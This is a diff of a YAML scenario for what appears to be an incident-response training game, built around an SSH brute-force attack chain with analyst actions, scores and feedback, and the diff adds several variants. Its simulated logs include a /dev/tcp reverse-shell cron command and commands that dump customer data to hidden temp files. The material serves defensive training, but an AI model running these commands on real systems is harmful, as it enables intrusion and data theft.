@@ -1,15 +1,15 @@
 # SSH brute force -> successful login -> persistence -> lateral movement -> exfiltration.
 #
 # Attack chain (hidden from the analyst):
-#   1. bruteforce        Password spraying against SSH on the public web server.
-#   2. initial_access    One login succeeds as the CI/CD 'deploy' account. No alert fires:
+#   1. bruteforce        Password spraying against SSH on a server open to the internet.
+#   2. initial_access    One login succeeds, with a service account. No alert fires:
 #                        the analyst has to find the success among the failures.
 #   3. persistence       Attacker plants an SSH key and a cron job.
-#   4. lateral_movement  Attacker reuses the deploy key to reach the customer portal API.
-#   5. exfiltration      Customer data leaves through srv-app-01. Terminal: breach.
+#   4. lateral_movement  Attacker uses the account to reach an internal server.
+#   5. exfiltration      Customer data leaves through that server. Terminal: breach.
 #
 # Throwing the attacker out is not enough once they have planted the key and the cron job:
-# unless srv-web-02 is reimaged, the cron job lets them back in 2 hours later (reentry).
+# unless the first machine is reimaged, the cron job lets them back in 2 hours later (reentry).
 
 id: ssh-bruteforce-01
 name: "SSH brute force leading to compromise"
@@ -24,12 +24,49 @@ assets:
   pivot_host: srv-app-01
   attacker_ips: ["185.220.101.14", "45.155.205.99"]   # rotates if blocked
   compromised_user: deploy
+  # How the company talks about these machines and this account.
+  service: "the public website"
+  service_team: "Web team"
+  service_down: "The public website is down and customers are calling."
+  service_slow: "The website is slow:"
+  account_down: "Our updates to the website fail:"
+  pivot_team: "Customer service"
+  pivot_down: "Customers can't log in to their portal any more."
+  loot: "The customer list"
+  theft_command: "psql -h srv-db-01 -U portal -c '\\copy customers TO /tmp/.c.csv CSV'"
+
+variants:
+  - target_host: srv-web-01
+  - target_host: srv-sftp-01
+    pivot_host: srv-bill-01
+    compromised_user: svc_transfer
+    service: "the file exchange with partners"
+    service_team: "Partner team"
+    service_down: "Our partners can't send or fetch their files."
+    service_slow: "The file exchange is slow:"
+    account_down: "The file transfers with our partners fail:"
+    pivot_team: "Finance"
+    pivot_down: "We can't send any customer invoices."
+    loot: "A year of customer invoices"
+    theft_command: "tar czf /tmp/.i.tgz /srv/invoices/2025"
+  - target_host: srv-help-01
+    pivot_host: srv-db-01
+    compromised_user: ext_helpdesk
+    service: "the helpdesk website"
+    service_team: "Customer service"
+    service_down: "The helpdesk website is down and customers are calling."
+    service_slow: "The helpdesk website is slow:"
+    account_down: "Our helpdesk supplier can't log in:"
+    pivot_team: "IT manager"
+    pivot_down: "The customer portal and the invoices don't work: the database is gone."
+    loot: "The customer database"
+    theft_command: "pg_dump -t customers -f /tmp/.d.sql production"
 
 initial_state: bruteforce
 
 states:
   bruteforce:
-    description: "Attacker brute-forces SSH on srv-web-02, cycling through common usernames"
+    description: "Attacker brute-forces SSH on {target_host}, cycling through common usernames"
     emits:
       - template: ssh_auth_failed
         rate: 400/min
@@ -49,26 +86,26 @@ states:
       isolate_host:
         target: "{target_host}"
         effect: contained
-        business_impact: 20          # srv-web-02 serves the public website
+        business_impact: 20          # customers or partners need it
         message:
-          sender: "Web team"
-          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+          sender: "{service_team}"
+          text: "{service_down} Was {target_host} taken offline on purpose?"
         score: +2
-        feedback: "This stopped the attack, but it also took the public website down. Nobody had broken in yet, so that was more than needed."
+        feedback: "This stopped the attack, but it also took {service} down. Nobody had broken in yet, so that was more than needed."
       disable_account:
         effect: contained
-        business_impact: 5           # breaks the deploy pipeline until re-enabled
+        business_impact: 5           # whatever uses it fails until re-enabled
         message:
-          sender: "Web team"
-          text: "Our updates to the website fail: the {compromised_user} account is locked. Can you tell us why?"
+          sender: "{service_team}"
+          text: "{account_down} the {compromised_user} account is locked. Can you tell us why?"
         score: +2
-        feedback: "The account they were about to break into can no longer log in. The website team can't publish updates until it is enabled again."
+        feedback: "The account they were about to break into can no longer log in. Whoever needs that account can't work until it is enabled again."
       close_false_positive:
         score: -3
         feedback: "This was a real brute force attack. Closing it doesn't stop the attacker."
 
   initial_access:
-    description: "A login succeeds with the 'deploy' account from the attacker's IP"
+    description: "A login succeeds with the '{compromised_user}' account from the attacker's IP"
     emits:
       - template: ssh_auth_success
         vars: { user: "{compromised_user}", src_ip: "{attacker_ip}", host: "{target_host}" }
@@ -89,10 +126,10 @@ states:
         effect: contained
         business_impact: 20
         message:
-          sender: "Web team"
-          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+          sender: "{service_team}"
+          text: "{service_down} Was {target_host} taken offline on purpose?"
         score: +3
-        feedback: "This stopped the attacker, but it also took the public website down. Disabling the account and killing its sessions was enough."
+        feedback: "This stopped the attacker, but it also took {service} down. Disabling the account and killing its sessions was enough."
       block_ip:
         effect: no_effect
         feedback: "The attacker was already logged in. Blocking their address doesn't end that session."
@@ -105,13 +142,13 @@ states:
         feedback: "This wiped the machine before anyone checked what the attacker did there. The evidence is gone."
       close_false_positive:
         score: -5
-        feedback: "The attacker is logged in as 'deploy'. Closing as FP let the attack continue."
+        feedback: "The attacker is logged in as '{compromised_user}'. Closing as FP let the attack continue."
 
   persistence:
-    description: "Attacker adds an SSH key to deploy's authorized_keys and a reverse-shell cron job"
+    description: "Attacker adds an SSH key to {compromised_user}'s authorized_keys and a reverse-shell cron job"
     emits:
       - template: file_created
-        vars: { path: "/home/deploy/.ssh/authorized_keys", host: "{target_host}", user: "{compromised_user}" }
+        vars: { path: "/home/{compromised_user}/.ssh/authorized_keys", host: "{target_host}", user: "{compromised_user}" }
       - template: cron_modified
         vars: { host: "{target_host}", user: "{compromised_user}" }
     sets: { hidden_persistence: true }
@@ -149,14 +186,14 @@ states:
           sets: { hidden_persistence: false }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +3
           feedback: "The evidence was saved first, and reinstalling removed the SSH key and the cron job."
         - effect: evidence_lost
           sets: { hidden_persistence: false }
           score: -2
-          feedback: "This wiped the machine before its evidence was collected. And if the 'deploy' account still works, the attacker can come straight back."
+          feedback: "This wiped the machine before its evidence was collected. And if the '{compromised_user}' account still works, the attacker can come straight back."
           delayed:
             after: 2h
             trigger_scenario_state: initial_access
@@ -166,20 +203,20 @@ states:
         effect: partially_contained
         business_impact: 20
         message:
-          sender: "Web team"
-          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+          sender: "{service_team}"
+          text: "{service_down} Was {target_host} taken offline on purpose?"
         score: +1
-        feedback: "This stops the attacker for now. But what they left on the machine still works once it is back online, and the website is down."
+        feedback: "This stops the attacker for now. But what they left on the machine still works once it is back online, and {service} is down."
       close_false_positive:
         score: -5
 
   lateral_movement:
-    description: "Attacker uses deploy's SSH key to log in to srv-app-01 from srv-web-02"
+    description: "Attacker uses the '{compromised_user}' account to log in to {pivot_host} from {target_host}"
     emits:
       - template: ssh_auth_success
-        vars: { user: "{compromised_user}", src_ip: "10.10.1.12", host: "{pivot_host}" }
+        vars: { user: "{compromised_user}", src_host: "{target_host}", host: "{pivot_host}" }
       - template: process_start
-        vars: { host: "{pivot_host}", user: "{compromised_user}", command_line: "psql -h srv-db-01 -U portal -c '\\copy customers TO /tmp/.c.csv CSV'" }
+        vars: { host: "{pivot_host}", user: "{compromised_user}", command_line: "{theft_command}" }
     alert:
       rule: "SSH from DMZ host to internal server"
       severity: P2
@@ -201,7 +238,7 @@ states:
         effect: contained
         sets: { credentials_revoked: true }
         score: +3
-        feedback: "This threw the attacker out of both machines. What they left on srv-web-02 still has to be removed."
+        feedback: "This threw the attacker out of both machines. What they left on {target_host} still has to be removed."
         delayed:
           after: 2h
           trigger_scenario_state: reentry
@@ -212,27 +249,27 @@ states:
           sets: { hidden_persistence: false }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +1
-          feedback: "This removed the SSH key and the cron job. The attacker had already moved on to srv-app-01, so it didn't stop them."
+          feedback: "This removed the SSH key and the cron job. The attacker had already moved on to {pivot_host}, so it didn't stop them."
         - target: "{target_host}"
           sets: { hidden_persistence: false, evidence_lost: true }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: -1
-          feedback: "This wiped the evidence before it was collected, and the attacker had already moved on to srv-app-01."
+          feedback: "This wiped the evidence before it was collected, and the attacker had already moved on to {pivot_host}."
       isolate_host:
         - target: "{pivot_host}"
           effect: partially_contained
-          business_impact: 15        # customer portal API down
+          business_impact: 15        # the internal service stops
           message:
-            sender: "Customer service"
-            text: "Customers can't log in to their portal any more. Is something wrong with {pivot_host}?"
+            sender: "{pivot_team}"
+            text: "{pivot_down} Is something wrong with {pivot_host}?"
           score: +2
-          feedback: "This stopped the data theft on srv-app-01. But the attacker can still use the 'deploy' account, and what they left on srv-web-02."
+          feedback: "This stopped the data theft on {pivot_host}. But the attacker can still use the '{compromised_user}' account, and what they left on {target_host}."
           delayed:
             after: 2h
             trigger_scenario_state: reentry
@@ -241,9 +278,9 @@ states:
           effect: no_effect
           business_impact: 20
           message:
-            sender: "Web team"
-            text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
-          feedback: "The attacker had already moved on to srv-app-01, so this only took the website down."
+            sender: "{service_team}"
+            text: "{service_down} Was {target_host} taken offline on purpose?"
+          feedback: "The attacker had already moved on to {pivot_host}, so this only took {service} down."
       block_ip:
         effect: no_effect
         feedback: "The attacker was working from inside the network by now, so blocking an outside address didn't stop them."
@@ -251,7 +288,7 @@ states:
         score: -5
 
   reentry:
-    description: "The cron job left on srv-web-02 connects to the attacker, who is back inside and looks for the customer data"
+    description: "The cron job left on {target_host} connects to the attacker, who is back inside and looks for the customer data"
     emits:
       - template: cron_job_run
         vars: { host: "{target_host}", user: "{compromised_user}", command_line: "/bin/bash -c 'bash -i >& /dev/tcp/{attacker_ip}/443 0>&1'" }
@@ -279,16 +316,16 @@ states:
           sets: { hidden_persistence: false }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +3
           feedback: "The evidence was saved first, and reinstalling removed the attacker's way back in."
         - effect: contained
           sets: { hidden_persistence: false, evidence_lost: true }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +1
           feedback: "Reinstalling removed the attacker's way back in. But the evidence of how they did it is gone as well."
       isolate_host:
@@ -296,10 +333,10 @@ states:
         effect: partially_contained
         business_impact: 20
         message:
-          sender: "Web team"
-          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+          sender: "{service_team}"
+          text: "{service_down} Was {target_host} taken offline on purpose?"
         score: +1
-        feedback: "This cuts the attacker off for now. What they left is still on the machine, and the website is down."
+        feedback: "This cuts the attacker off for now. What they left is still on the machine, and {service} is down."
       disable_account+kill_sessions:
         effect: no_effect
         feedback: "The attacker came back through the cron job, not through a login, so this didn't stop them."
@@ -310,7 +347,7 @@ states:
         score: -5
 
   exfiltration:
-    description: "Customer table exfiltrated from srv-app-01 to the attacker over HTTPS"
+    description: "{loot} was sent from {pivot_host} to the attacker"
     emits:
       - template: network_flow
         rate: 30/min
@@ -338,8 +375,8 @@ terminal_states:
           sets: { hidden_persistence: false }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +2
           feedback: "The evidence was saved first, and reinstalling removed the SSH key and the cron job. The attacker has no way back."
         - when: { hidden_persistence: true }
@@ -347,8 +384,8 @@ terminal_states:
           sets: { hidden_persistence: false }
           business_impact: 10
           message:
-            sender: "Web team"
-            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+            sender: "{service_team}"
+            text: "{service_slow} {target_host} is being reinstalled. Please tell us when it is back."
           score: +1
           feedback: "This removed what the attacker left to get back in. But it also wiped the evidence, which nobody had collected yet."
   exfiltration: { outcome: breach, damage: 80 }
